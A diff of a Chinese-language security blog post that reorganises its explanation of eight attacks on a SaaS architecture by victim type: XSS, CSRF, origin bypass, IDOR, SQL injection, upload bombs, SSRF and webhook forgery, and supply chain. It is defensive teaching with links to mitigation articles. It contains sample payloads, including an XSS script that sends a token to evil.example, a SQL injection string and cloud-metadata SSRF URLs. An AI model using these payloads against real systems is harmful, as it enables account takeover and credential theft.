@@ -30,32 +30,46 @@ title: "攻擊發生在哪裡：從系統架構畫出信任邊界與威脅地圖
 
 ![Universal SaaS architecture map: security threats and traffic / outage / CAP boundaries](diagram:security-threat-map)
 
-以下用**「攻擊者送什麼 → 系統錯在哪 → 發生什麼後果」**的三步驟，把地圖上這八種攻擊具體拆解清楚：
+以下依照**受害對象是誰**（對齊架構圖由左到右，再到底部管線），用統一的「**受害對象 → 具體手法 → 實際後果**」拆解這八種攻擊：
 
-1. **XSS（Cross-Site Scripting，跨站腳本攻擊）——*瀏覽器渲染流*：**
-   攻擊者把自己的帳號名稱或留言填成 `<script>fetch("https://evil.example/steal?t="+localStorage.token)</script>`。如果網站沒把 `<` 轉義成純文字 `&lt;`（例如直接塞進 `innerHTML` 或 `dangerouslySetInnerHTML`），而是原封不動拼進 HTML，受害者打開頁面時，瀏覽器會把那段文字當成你網站自己的程式碼執行，悄悄把 `localStorage` 裡的登入 token 寄給攻擊者，或冒充受害者呼叫你的 API。*（[XSS 原理](/blog/xss-from-first-principles)、[Strict CSP](/blog/strict-csp-vs-allowlists)）*
+### A. 針對使用者與瀏覽器（Client-side）
 
-2. **CSRF（Cross-Site Request Forgery，跨站請求偽造）——*瀏覽器 → Edge / BFF cookie 流*：**
-   受害者已經登入 `app.example.com`（瀏覽器裡存著 session cookie），接著點進攻擊者的惡意網頁 `evil.example`。該網頁藏著一個 `<form action="https://app.example.com/api/projects/123" method="POST">` 並用 JS 自動送出。瀏覽器看到目標是 `app.example.com`，就會**自動附上受害者的 session cookie**；如果 cookie 沒設 `SameSite=Lax` 且伺服器沒檢查 `Origin`/`Sec-Fetch-Site`，伺服器就會誤以為是本人操作而直接執行。*（[CSRF、CORS 與 SameSite](/blog/csrf-cors-and-samesite)）*
+1. **XSS（Cross-Site Scripting，跨站腳本攻擊）——*受害對象：終端使用者的瀏覽器與帳號***
+   - **手法：** 攻擊者把帳號名稱或留言填成 `<script>fetch("https://evil.example/steal?t="+localStorage.token)</script>`。若網站沒把 `<` 轉義成純文字 `&lt;`（例如直接塞進 `innerHTML` 或 `dangerouslySetInnerHTML`），瀏覽器會把它當成網站自己的程式。
+   - **後果：** 惡意 JS 直接在受害者瀏覽器裡以你的網域權限執行，偷走 `localStorage` 的 token、讀走畫面私密資料，或冒充受害者呼叫 API。*（[XSS 原理](/blog/xss-from-first-principles)、[Strict CSP](/blog/strict-csp-vs-allowlists)）*
 
-3. **DDoS（Distributed Denial of Service，分散式阻斷服務）、暴力破解與 Origin Bypass（繞過邊緣層）——*網際網路 → Edge → Origin 流*：**
-   攻擊者一是動員大量 IP 狂打昂貴的 endpoint（寄登入驗證信、搜尋、上傳）耗光 CPU 與預算；二是從舊 DNS 紀錄或憑證日誌查出你源站伺服器的真實 IP，繞過 CDN 直連進去，並每次請求自填一個假的 `CF-Connecting-IP: 198.51.100.42` header，輕鬆躲過防火牆與 IP 限流。*（[Rate limiting](/blog/rate-limiting-and-abuse-control)、[邊緣層安全](/blog/edge-security-layer)）*
+2. **CSRF（Cross-Site Request Forgery，跨站請求偽造）——*受害對象：已登入使用者的瀏覽器 cookie***
+   - **手法：** 受害者已登入 `app.example.com`（瀏覽器存著 session cookie），接著點進攻擊者的網頁 `evil.example`；該網頁藏著一個自動送出的 `<form action="https://app.example.com/api/projects/123" method="POST">`。因為目標網域相同，瀏覽器會自動附上受害者的 cookie。
+   - **後果：** 若 cookie 沒設 `SameSite=Lax` 且伺服器沒檢查 `Origin`/`Sec-Fetch-Site`，伺服器就會誤以為是本人操作而執行刪改。*（[CSRF、CORS 與 SameSite](/blog/csrf-cors-and-samesite)）*
 
-4. **IDOR（Insecure Direct Object Reference，不安全物件直接參考）與授權失效——*Web (BFF) / API Client → Core API 流*：**
-   OWASP API 安全榜首。已登入的攻擊者（租戶 B）看到自己專案的 API 是 `GET /v1/projects/proj_102`，於是拿著自己完全合法的登入 token，手動把網址改成 `GET /v1/projects/proj_101`（或從 log／分享連結看到的 UUID）。如果後端只驗了*你是誰*（token 有效），SQL 卻只寫 `SELECT * FROM projects WHERE id = $1`、漏掉 `AND tenant_id = $2`，就會直接把租戶 A 的私密資料吐給 B。*（[AuthN vs AuthZ](/blog/authn-authz-and-idor)）*
+### B. 針對伺服器、API 與資料層（Server-side）
 
-5. **SQLi（SQL Injection，SQL 注入）與資料竄改——*API → DB & Object Storage 流*：**
-   如果後端直接用字串拼接組 SQL（例如 `"SELECT * FROM users WHERE email = '" + input + "'"`），攻擊者在輸入框填進 `' OR '1'='1' --`，就能改寫整條 SQL 條件，直接繞過登入或倒出整張資料表。更廣義的**資料竄改**則是程式 bug 或權限過大的 DB 帳號覆寫不可變歷史紀錄，或物件儲存裡的檔案被偷換卻沒做 SHA-256 驗證。*（[資料庫層完整性](/blog/database-level-integrity)）*
+3. **DDoS（Distributed Denial of Service，分散式阻斷服務）、暴力破解與 Origin Bypass——*受害對象：邊緣層與源站伺服器***
+   - **手法：** 一是動員大量 IP 狂打昂貴 endpoint（寄登入信、搜尋、上傳）；二是從舊 DNS 或憑證日誌查出源站真實 IP 直接連線，每次請求偽造不同的 `CF-Connecting-IP: 198.51.100.42`。
+   - **後果：** 整層繞過 CDN 防火牆與 IP 限流，耗光源站 CPU、記憶體與雲端帳單預算。*（[Rate limiting](/blog/rate-limiting-and-abuse-control)、[邊緣層安全](/blog/edge-security-layer)）*
 
-6. **惡意檔案上傳與解壓縮炸彈——*API → Async Worker → Storage 流*：**
-   前端的 `<input accept="image/png">` 用一行 `curl` 就能繞過。攻擊者把惡意 HTML／JS 檔改名成 `logo.png`（MIME 偽造），或在 SVG 圖片的 XML 裡偷塞 `<script>` 上傳；若伺服器只看檔名而不驗二進位檔頭（magic bytes）與淨化 SVG，瀏覽器打開該檔案時就會執行攻擊腳本。或者上傳壓縮後只有 50 KB、標頭卻宣告 50,000 × 50,000 像素的 PNG，圖片 worker 一解壓就瞬間吃掉數 GB 記憶體而 OOM（記憶體耗盡）當機。*（[處理不可信上傳](/blog/handling-untrusted-uploads)）*
+4. **IDOR（Insecure Direct Object Reference，不安全物件直接參考）與授權失效——*受害對象：API 裡其他租戶的資料***
+   - **手法：** OWASP API 安全榜首。已登入的租戶 B 看到 `GET /v1/projects/proj_102`，拿著自己合法的 token 手動改成 `GET /v1/projects/proj_101`（或外洩的 UUID）送出；後端只驗 token 有效，SQL 卻只寫 `WHERE id = $1`、漏掉 `AND tenant_id = $2`。
+   - **後果：** 租戶 B 跨租戶讀取、修改或刪除租戶 A 的私密資料。*（[AuthN vs AuthZ](/blog/authn-authz-and-idor)）*
 
-7. **SSRF（Server-Side Request Forgery，伺服器端請求偽造）與偽造 Webhook——*API ↔ External Services 雙向流*：**
-   - **SSRF（出站攻擊）：** 當你的網站提供「貼網址產生連結預覽／抓網站頭像」功能時，攻擊者不貼一般網站，改貼 `http://169.254.169.254/latest/meta-data/`（雲端主機內建的憑證介面）或 `http://127.0.0.1:6379`（內網 Redis）。後端從內網幫他發請求並把回應吐出來，等於替攻擊者偷走雲端 IAM 憑證或探測自家內網。*（[防禦 SSRF](/blog/preventing-ssrf)）*
-   - **偽造 Webhook（入站攻擊）：** 金流或寄信服務通知你時打的是公開網址（如 `POST /v1/webhooks/stripe`）且不帶登入 cookie。網路上任何猜到這條網址的人都能用 `curl` 送一包假的 `"payment.succeeded"` JSON 進來——除非伺服器對原始 bytes 驗證供應商的密碼學簽章。*（[Webhook 安全](/blog/webhook-security)）*
+5. **SQLi（SQL Injection，SQL 注入）與資料竄改——*受害對象：資料庫與物件儲存***
+   - **手法：** 後端若用字串拼接組 SQL（`"SELECT * FROM users WHERE email = '" + input + "'"`），攻擊者填進 `' OR '1'='1' --` 就能改寫查詢語意；更廣義的竄改則是程式 bug 或過大權限的 DB 帳號覆寫不可變歷史紀錄，或偷換物件儲存裡的檔案。
+   - **後果：** 繞過驗證、整張表被倒出或清空，或歷史資料與檔案在不知情下被改寫。*（[資料庫層完整性](/blog/database-level-integrity)）*
 
-8. **供應鏈攻擊與密鑰外洩（Supply Chain & Secret Leaks）——*建置與部署管線（CI/CD）*：**
-   工程師不小心把含資料庫密碼或 API key 的 `.env` commit 進 git（就算下一個 commit 刪掉，歷史紀錄裡依然留著）；或是某個遭劫持的 npm／PyPI 套件在 CI 跑安裝時執行惡意 `postinstall` 腳本，在第一個正式使用者請求進來之前就把部署密鑰偷走。*（[密鑰管理](/blog/secrets-management)、[供應鏈安全](/blog/supply-chain-security)）*
+6. **惡意檔案上傳與解壓縮炸彈——*受害對象：背景 worker、物件儲存與開檔者***
+   - **手法：** 前端 `<input accept="image/png">` 用一行 `curl` 就能繞過。攻擊者把 HTML／JS 改副檔名成 `logo.png`（MIME 偽造）、在 SVG 裡偷塞 `<script>`，或上傳壓縮後 50 KB、檔頭卻宣告 50,000 × 50,000 像素的 PNG。
+   - **後果：** 沒驗 magic bytes 就開檔會執行惡意腳本；圖片 worker 解壓超大像素會瞬間吃光數 GB 記憶體而 OOM（Out of Memory）當機。*（[處理不可信上傳](/blog/handling-untrusted-uploads)）*
+
+7. **SSRF（Server-Side Request Forgery，伺服器端請求偽造）與偽造 Webhook——*受害對象：自家內網與 webhook 處理器***
+   - **手法（SSRF · 出站）：** 在「貼網址產生預覽」功能裡，攻擊者改貼 `http://169.254.169.254/latest/meta-data/`（雲端主機憑證介面）或 `http://127.0.0.1:6379`（內網 Redis），讓你的伺服器從內網幫他發請求。
+   - **手法（偽造 Webhook · 入站）：** 金流／寄信服務打進公開 `/v1/webhooks/*` 時不帶使用者 cookie，任何猜到網址的人都能用 `curl` 送假 `"payment.succeeded"` JSON，除非伺服器對原始 bytes 驗證密碼學簽章。
+   - **後果：** 雲端 IAM 憑證或內網服務外洩，或假事件竄改帳務與帳號狀態。*（[防禦 SSRF](/blog/preventing-ssrf)、[Webhook 安全](/blog/webhook-security)）*
+
+### C. 針對建置與部署管線（Pipeline-side）
+
+8. **供應鏈攻擊與密鑰外洩（Supply Chain & Secret Leaks）——*受害對象：Git 倉庫、CI 環境與正式環境密鑰***
+   - **手法：** 工程師誤把含資料庫密碼或 API key 的 `.env` commit 進 git（就算下一個 commit 刪掉，歷史裡仍在），或遭劫持的 npm／PyPI 套件在 CI 安裝時執行惡意 `postinstall` 腳本。
+   - **後果：** 正式環境憑證外洩，或在第一個使用者請求進來之前就把後門送進產品。*（[密鑰管理](/blog/secrets-management)、[供應鏈安全](/blog/supply-chain-security)）*
 
 ## 高流量衝擊、網路分區與 CAP：可用性本身就是資安
 
